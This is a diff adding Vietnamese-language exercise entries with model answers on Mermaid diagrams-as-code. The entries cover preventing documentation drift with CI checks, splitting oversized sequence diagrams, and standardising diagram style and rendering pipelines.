+            ! grep -En '^\s*[A-Z]\s*(-->|\[\"[A-Z]\"\])' docs/diagrams/*.mmd
+            npx -y @mermaid-js/mermaid-cli -i docs/diagrams/system-context.mmd -o build/system-context.svg
+            ```
+          - **Case biên tự thực hành:**
+            - *Biên 1:* Khi một dịch vụ vừa nhận REST từ Gateway vừa tiêu thụ Kafka từ Payment Service, chỉ giữ **1 nút duy nhất** mang ID `invSvc` và kéo hai mũi tên từ hai nguồn khác nhau về `invSvc` để không tạo nút trùng.
+            - *Biên 2:* Nếu nhãn mũi tên quá dài khiến hai hộp bị đẩy ra xa quá mức, rút gọn theo chuẩn `<Protocol>: <ContractName>` (VD: `Kafka: OrderPaid.v1`) và liệt kê schema JSON chi tiết ở bảng bên dưới.
+        readmeRelated: {anchorList: []}
+      - index: 1
+        situation: "Một hệ thống tạo sơ đồ kiến trúc thủ công và sơ đồ trong README không được cập nhật khi nhóm tách service thanh toán thành hai phần; nhân viên trực sự cố dựa vào sơ đồ cũ nên kiểm tra nhầm dịch vụ. Người học cần đánh giá trách nhiệm cập nhật sơ đồ cùng mã nguồn và những dấu hiệu có thể kiểm tra để phát hiện sai lệch."
+        resolve: "Gắn yêu cầu cập nhật sơ đồ Mermaid trong README/tài liệu kiến trúc vào cùng pull request và Definition of Done mỗi khi có thay đổi ranh giới service, tên dịch vụ, topic hoặc luồng gọi chính. Thiết lập quy trình rà soát định kỳ hoặc script đối chiếu tự động trong CI kiểm tra sự tồn tại của các tên service/module đang tham chiếu trong tệp tài liệu so với danh sách service thực tế (hoặc cấu hình triển khai) để phát hiện sớm sai lệch giữa kiến trúc vận hành và tài liệu."
+        knowledge: "Tài liệu kiến trúc tách rời quy trình thay đổi mã nguồn tất yếu bị lỗi thời (documentation drift) và gây hậu quả trực tiếp khi vận hành xử lý sự cố. Lợi thế lớn nhất của mô hình Diagrams-as-Code bằng Mermaid là đặt sơ đồ chung kho lưu trữ Git với mã nguồn, cho phép cùng review, kiểm tra dấu hiệu sai lệch và cập nhật đồng thời trong một commit."
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+          - **Nguyên nhân gốc rễ:** Đặt trách nhiệm cập nhật sơ đồ tách rời khỏi Pull Request thay đổi cấu trúc service, và không có cơ chế tự động phát hiện độ lệch giữa tên service trong tài liệu với cấu hình triển khai thực tế (`docker-compose.yml` / `services/`).
+          - **Phản ví dụ gây chẩn đoán nhầm khi trực sự cố:**
+            - Nhóm tách `payment-service` thành `payment-gateway-svc` và `payment-ledger-svc` từ 2 tháng trước.
+            - README vẫn vẽ hộp `payment-service`; khi có lỗi ghi sổ cái lúc 02:00 sáng, kỹ sư trực tìm log ở `payment-gateway-svc` suốt 30 phút mới biết đã tách sang `payment-ledger-svc`.
+
+          ### 2. Hiện vật thực hành: Cập nhật Sơ đồ + DoD Đồng bộ PR + Script CI Kiểm tra Drift Tên Service
+          Cập nhật sơ đồ phản ánh đúng 2 service mới và nhúng script đối chiếu tự động trong CI:
+
+          ```mermaid
+          flowchart LR
+              orderSvc["Order Service (order-svc)"] -->|"REST: /authorize"| payGw["Payment Gateway (payment-gateway-svc)"]
+              payGw -.->|"Kafka: PaymentAuthorized"| payLedger["Payment Ledger (payment-ledger-svc)"]
+          ```
+
+          ```python
+          # scripts/check_diagram_service_drift.py (Đối chiếu tên service trong README với danh sách triển khai)
+          import re, sys, yaml
+
+          compose = yaml.safe_load(open("docker-compose.yml", encoding="utf-8"))
+          active_services = set(compose.get("services", {}).keys())
+          readme = open("README.md", encoding="utf-8").read()
+
+          # Tìm các tên service dạng (xxx-svc) đang ghi trong sơ đồ README
+          referenced = set(re.findall(r"\(([a-z0-9-]+-svc)\)", readme))
+          missing = referenced - active_services
+          if missing:
+              print(f"DRIFT DETECTED: README diagrams reference retired/renamed services: {missing}")
+              sys.exit(1)
+          print("PASS: All diagram service references match docker-compose.yml:", sorted(referenced))
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+          - **Tiêu chí kiểm chứng (PR & CI Gate):**
+            1. Chạy `python3 scripts/check_diagram_service_drift.py`: nếu tách/đổi tên service trong `docker-compose.yml` mà quên cập nhật `README.md`, CI báo lỗi `DRIFT DETECTED` ngay tại PR đó.
+            2. Đưa mục `[ ] Đã cập nhật sơ đồ kiến trúc Mermaid nếu thay đổi ranh giới/luồng service` vào `.github/pull_request_template.md` (Definition of Done).
+          - **Case biên tự thực hành:**
+            - *Biên 1:* Khi thêm một service mới hoàn toàn (ví dụ `fraud-check-svc`) vào `docker-compose.yml`, script kiểm tra chiều ngược lại (`active_services - referenced`) có thể phát hiện service mới chưa hề xuất hiện trong tài liệu tổng quan (cần lọc bỏ các infra service như `postgres`, `redis` bằng danh sách hoặc suffix `-svc`).
+            - *Biên 2:* Khi một service đang chạy chế độ chuyển tiếp song song (Strangler Fig), đánh dấu rõ trên nhãn sơ đồ `payment-service [DEPRECATED -> Q1]` thay vì xóa vội trước khi tắt hẳn.
+        readmeRelated: {anchorList: []}
+      - index: 2
+        situation: "Một sequence diagram có hơn ba mươi participant và hàng trăm message, khi nhúng vào Markdown phải cuộn ngang rất xa; nhóm muốn giữ nguyên vì tất cả tương tác đều 'đúng'. Đội cần cân nhắc chia theo kịch bản, mức chi tiết và khả năng truy vết giữa các sơ đồ con mà không làm mất bối cảnh."
+        resolve: "Thay vì giữ một sequence diagram khổng lồ hơn 30 participant, chia nhỏ thành một sơ đồ tổng quan cấp cao (chỉ giữ 5-8 hệ thống/bounded context chính) và các sơ đồ con theo từng kịch bản nghiệp vụ độc lập (như đặt chỗ, thanh toán, hủy/hoàn tiền). Tại điểm chuyển tiếp giữa các kịch bản, dùng ghi chú tham chiếu hoặc liên kết Markdown rõ ràng dẫn sang sơ đồ con tương ứng để giữ nguyên khả năng truy vết mà người đọc không phải cuộn ngang quá mức."
+        knowledge: "Tính đúng đắn chi tiết không đồng nghĩa với tính hữu dụng của tài liệu; khi một sequence diagram vượt quá khoảng 10-12 participant, độ rộng ngang và số lượng mũi tên vượt ngưỡng nhận thức của người đọc. Kỹ thuật phân rã theo kịch bản (scenario-based decomposition) kết hợp sơ đồ tổng quan và liên kết truy vết giữ trọn ngữ cảnh hệ thống trong khi tối ưu khả năng tiếp thu."
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+          - **Nguyên nhân gốc rễ:** Đồng nhất "đầy đủ chi tiết tất cả 30 dịch vụ vào 1 sơ đồ" với tài liệu chất lượng cao; vượt quá ngưỡng nhận thức (~10–12 participant) khiến độ rộng SVG thành hàng nghìn pixel và người đọc mất dấu đường sống (lifeline) khi cuộn ngang.
+          - **Phản ví dụ sơ đồ khổng lồ không đọc được:**
+            - Một `sequenceDiagram` chứa 32 cột + 180 mũi tên: trên laptop 13 inch, chữ co lại không đọc được hoặc phải kéo thanh cuộn ngang liên tục giữa cột 2 và cột 29.
+
+          ### 2. Hiện vật thực hành: Phân rã 2 Tầng (Overview + Scenario Sub-Diagrams) & Bảng Truy vết
+          Tách thành **1 sơ đồ tổng quan cấp Bounded Context (5 cột)** + các **sơ đồ con theo kịch bản (<= 7 cột/sơ đồ)** kèm điểm neo tham chiếu:
+
+          ```mermaid
+          %% Sơ đồ cấp 1: Tổng quan luồng Đặt vé Đầu-Cuối (Chỉ 5 thực thể chính)
+          sequenceDiagram
+              actor User as Khách hàng
+              participant Edge as API Gateway
+              participant Booking as Booking Domain
+              participant Payment as Payment Domain
+              participant Notify as Notification
+
+              User->>Edge: Đặt vé & Thanh toán
+              Edge->>Booking: 1. Giữ chỗ & Tạo đơn (Xem booking-hold.md)
+              Booking-->>Edge: Mã đơn PENDING
+              Edge->>Payment: 2. Thanh toán (Xem payment-flow.md)
+              Payment-->>Booking: Sự kiện OrderPaid
+              Booking-)Notify: 3. Gửi vé điện tử (Xem notify-flow.md)
+          ```
+
+          ```mermaid
+          %% Sơ đồ con cấp 2 (docs/scenarios/payment-flow.md): Chi tiết riêng pha Thanh toán
+          sequenceDiagram
+              participant Edge as API Gateway
+              participant PayAPI as Payment API
+              participant Ledger as Payment Ledger
+              participant Gateway as External Gateway
+
+              Edge->>PayAPI: POST /payments
+              PayAPI->>Gateway: Authorize
+              Gateway-->>PayAPI: Authorized
+              PayAPI->>Ledger: Record Transaction
+              Ledger-->>PayAPI: OK
+              PayAPI-->>Edge: 202 Accepted
+          ```
+
+          | Kịch bản chi tiết | Số participant | Điểm kích hoạt từ Sơ đồ Tổng quan | Tài liệu sơ đồ con |
+          | :--- | :---: | :--- | :--- |
+          | Kịch bản 1: Giữ ghế & Tồn kho | 5 | Bước 1 (`Booking Domain`) | `docs/scenarios/booking-hold.md` |
+          | Kịch bản 2: Xử lý thanh toán & Sổ cái | 4 | Bước 2 (`Payment Domain`) | `docs/scenarios/payment-flow.md` |
+          | Kịch bản 3: Hoàn tiền & Hủy vé | 6 | Nhánh ngoại lệ | `docs/scenarios/refund-flow.md` |
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+          - **Lệnh kiểm chứng ngưỡng độ phức tạp trên CI:**
+            ```python
+            # Kiểm tra mọi sequenceDiagram không vượt quá 10 participant để tránh cuộn ngang quá mức
+            # (Đếm số dòng participant/actor trong mỗi khối sequenceDiagram)
+            ```
+            Chạy `npx -y @mermaid-js/mermaid-cli -i docs/overview-seq.mmd -o build/overview-seq.svg` và xác nhận sơ đồ tổng quan hiển thị rõ nét trong chiều rộng chuẩn `<= 1000px`.
+          - **Case biên tự thực hành:**
+            - *Biên 1:* Khi tách ra nhiều sơ đồ con, làm sao đảm bảo tên participant trung tâm (như `API Gateway`, `Payment Domain`) khớp nhau giữa sơ đồ cấp 1 và cấp 2? Hãy duy trì một bảng từ điển `participant ID` dùng chung trong `docs/diagrams/CONVENTIONS.md`.
+            - *Biên 2:* Sử dụng tính năng `box <color> <Domain Name> ... end` của Mermaid `sequenceDiagram` trong sơ đồ con để gom nhóm các dịch vụ nội bộ thuộc cùng một domain, tăng độ rõ ranh giới.
+        readmeRelated: {anchorList: []}
+      - index: 3
+        situation: "Một nhóm đang chuẩn hóa tài liệu kỹ thuật muốn dùng Mermaid cho flowchart, class, ER, state và Gantt, nhưng mỗi người chọn kiểu nhãn, hướng đồ thị, theme và cách xuất file khác nhau; người đọc khó so sánh các bản thiết kế. Người học cần đánh giá quy ước trình bày và phép kiểm tra tài liệu để sơ đồ luôn tái tạo được từ văn bản."
+        resolve: "Ban hành bộ quy chuẩn viết Mermaid thống nhất (Style Guide) kèm tệp mermaid-config.json dùng chung trong repository: chuẩn hóa hướng đồ thị mặc định cho từng loại sơ đồ (ví dụ flowchart TD cho luồng xử lý), quy tắc đặt ID/nhãn, không nhúng theme cục bộ vào từng sơ đồ, và quy định một lệnh hoặc pipeline CI duy nhất chạy mermaid-cli (mmdc) để vừa kiểm tra parse vừa xuất lại toàn bộ artifact SVG/PNG. Tuyệt đối cấm chỉnh sửa thủ công các file ảnh đã xuất để mọi sơ đồ luôn tái tạo 100% từ văn bản nguồn."
+        knowledge: "Tính tái tạo (reproducibility) của Diagrams-as-Code đòi hỏi mã nguồn văn bản Mermaid là nguồn chân lý duy nhất, còn cấu hình trình bày (theme, font, kích thước) và quy trình sinh ảnh phải được tập trung hóa. Việc chuẩn hóa quy ước giữa các loại sơ đồ (flowchart, class, ER, state, Gantt) kết hợp kiểm tra tự động trên CI giúp các tài liệu thiết kế đồng nhất và dễ đối chiếu lâu dài."
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+          - **Nguyên nhân gốc rễ:** Thiếu chuẩn viết tập trung (Style Guide) và thiếu một pipeline xuất ảnh duy nhất, dẫn đến mỗi người nhúng theme khác nhau (`dark`, `forest`, `default`), chọn hướng đồ thị khác nhau và chỉnh sửa thủ công file `.svg`/`.png` sau khi xuất.
+          - **Phản ví dụ mất tính tái tạo (Non-Reproducible Diagrams):**
+            - Kỹ sư A xuất SVG bằng web Mermaid Live Editor rồi mở Figma kéo chỉnh lại vị trí mũi tên và lưu đè `arch.svg`. Lần sau kỹ sư B sửa file `.mmd` và chạy `mmdc` xuất lại `arch.svg` -> mọi chỉnh sửa tay trong Figma bị xóa sạch hoặc hai bản lệch hẳn nhau.
+
+          ### 2. Hiện vật thực hành: Mermaid Style Guide + `mermaid-config.json` + Single Build Pipeline
+          Thiết lập một nguồn chân lý duy nhất (`.mmd` / khối Markdown) + một file cấu hình chung + một lệnh build/verify tập trung:
+
+          | Loại sơ đồ | Hướng / Cú pháp chuẩn đội | Quy tắc đặt ID & Nhãn |
+          | :--- | :--- | :--- |
+          | `flowchart` | `flowchart TD` cho luồng xử lý; `flowchart LR` cho kiến trúc ngắn | ID camelCase, nhãn chứa ký tự đặc biệt luôn bọc `"..."`, cạnh quyết định có nhãn |
+          | `sequenceDiagram` | Khai báo đủ `participant id as Label` ở đầu, dùng `autonumber` | Nhánh điều kiện dùng `alt/loop/opt`, tách activation async |
+          | `classDiagram` | Phân biệt rõ `*--`, `o--`, `<|--`, `..|>`, `..>` | Bắt buộc ghi `<<interface>>` cho port/abstraction |
+          | `erDiagram` | Ghi đủ kiểu dữ liệu, `PK`, `FK`, `UK` và chú thích `"..."` | Khóa nối rõ ràng bằng surrogate `PK` / `FK` |
+          | `stateDiagram-v2` | Nối từ `[*]` và kết thúc về `[*]` | Mọi cạnh có `: event [guard]` |
+          | `gantt` | `dateFormat YYYY-MM-DD`, chỉ đặt ngày ở task đầu | Task sau dùng `:id, after prevId, duration` + `:milestone` |
+
+          ```json
+          // config/mermaid-config.json (Cấu hình trình bày dùng chung toàn repo)
+          {
+            "theme": "neutral",
+            "securityLevel": "strict",
+            "flowchart": { "curve": "basis", "htmlLabels": true },
+            "themeVariables": { "fontFamily": "Noto Sans, Liberation Sans, sans-serif" }
+          }
+          ```
+
+          ```json
+          // package.json (Một cửa duy nhất để kiểm tra và tái tạo artifact)
+          {
+            "devDependencies": { "@mermaid-js/mermaid-cli": "10.9.1" },
+            "scripts": {
+              "diagrams:lint": "node scripts/validate-mermaid-blocks.mjs",
+              "diagrams:build": "for f in docs/diagrams/*.mmd; do npx mmdc -i \"$f\" -c config/mermaid-config.json -o \"docs/rendered/$(basename \"$f\" .mmd).svg\"; done"
+            }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+          - **Lệnh kiểm chứng tính tái tạo 100% trên CI:**
+            ```bash
+            npm run diagrams:lint
+            npm run diagrams:build
+            # Xác nhận file ảnh trong docs/rendered/ khớp 100% với mã nguồn .mmd (không có sửa tay ngoài luồng)
+            git diff --exit-code docs/rendered/
+            ```
+            Nếu ai đó sửa tay file SVG hoặc sửa `.mmd` mà quên chạy `npm run diagrams:build`, lệnh `git diff --exit-code docs/rendered/` trên CI sẽ fail ngay để nhắc đồng bộ.
+          - **Case biên tự thực hành:**
+            - *Biên 1:* Nếu dùng cùng `mmdc` trên macOS và Linux CI khiến byte SVG hơi khác nhau do metadata hoặc font, không commit file SVG vào Git mà **chỉ lưu mã nguồn `.mmd`/`.md` trong Git** và để CI xuất SVG/PNG ở bước publish artifact (chỉ giữ `npm run diagrams:lint` trong PR gate).
+            - *Biên 2:* Cấm chèn `%%{init:...}%%` cục bộ trong từng sơ đồ bằng một quy tắc grep trong `npm run diagrams:lint` để mọi sơ đồ tuân thủ 100% `config/mermaid-config.json`.
+        readmeRelated: {anchorList: []}
